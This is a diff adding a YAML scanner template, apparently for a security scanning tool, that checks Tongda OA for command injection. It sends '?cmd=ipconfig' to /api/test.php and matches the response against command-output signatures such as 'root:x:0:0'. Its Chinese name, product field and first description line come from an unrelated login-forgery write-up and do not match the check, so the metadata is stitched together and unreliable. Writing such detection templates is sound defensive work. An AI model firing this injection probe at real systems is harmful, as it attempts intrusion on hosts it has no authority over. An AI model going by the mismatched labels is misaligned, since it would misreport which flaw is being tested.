@@ -1,0 +1,72 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2989
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /api/test.php?cmd=ipconfig
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入回显命令输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: "uid=\ngid=\nnt authority\\\nnt authority\\system\nnt-authority\nWindows IP Configuration\nEthernet adapter\nPPP adapter\nroot:x:0:0\nLinux version\ntotal \nDirectory of"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - tongda
+Tags:
+  - rce
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 代码审计 - 通达 OA 任意用户登录漏洞（匿名 RCE）分析 - zrools
+    Description: |-
+      -------------------- 伪造任意用户（含管理员）登录漏洞的触发点在扫码登录功能，服务端只取了 UID 来做用户身份鉴别，由于 UID 是整型递增 ID，从而导致可以登录指定 UID 用户（admin 的缺省 UID 为 1）。
+      命令注入回显命令输出，响应命中任一命令输出特征（uid=/nt authority/ipconfig 等）即判定。
+      命令被禁用、输出被吞或接口需鉴权时漏报；特征串误现于正常页面时可能误报，命中后建议复核。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 代码审计 - 通达 OA 任意用户登录漏洞（匿名 RCE）分析 - zrools
+  en:
+    Name: Tongda OA Remote Command Execution (Echo)
+    Description: |-
+      Command injection echoing command output; any command-output signature (uid=/nt authority/ipconfig etc.) confirms it.
+      Misses when command execution is disabled or output is swallowed; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
